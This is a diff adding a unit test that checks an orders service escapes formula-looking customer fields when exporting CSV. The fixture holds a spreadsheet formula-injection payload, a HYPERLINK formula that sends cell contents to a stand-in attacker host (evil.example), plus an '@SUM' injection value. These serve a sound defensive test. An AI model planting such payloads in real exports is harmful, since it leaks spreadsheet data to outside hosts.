@@ -1269,6 +1269,27 @@ describe('OrdersService', () => {
       }
     }
 
+    it('exports a formula-looking customer name as literal text (#764)', async () => {
+      mockPrismaService.order.findMany.mockResolvedValueOnce([
+        buildOrderForExport({
+          shippingAddress: {
+            fullName: '=HYPERLINK("https://evil.example/?"&A2,"Open")',
+            addressLine1: '@SUM(A1:A9)',
+            city: 'New York',
+            postalCode: '10001',
+            country: 'US',
+          },
+        }),
+      ])
+
+      const csv = await ordersService.exportToCsv({})
+      const orderRow = csv.split('\r\n')[1] ?? ''
+
+      expect(orderRow).toContain('"\'=HYPERLINK(""https://evil.example/?""&A2,""Open"")"')
+      expect(orderRow).not.toMatch(/,=HYPERLINK|,"=HYPERLINK/)
+      expect(orderRow).toContain(',104.98,')
+    })
+
     it('returns just the header row when no orders match the filters', async () => {
       mockPrismaService.order.findMany.mockResolvedValueOnce([])
 
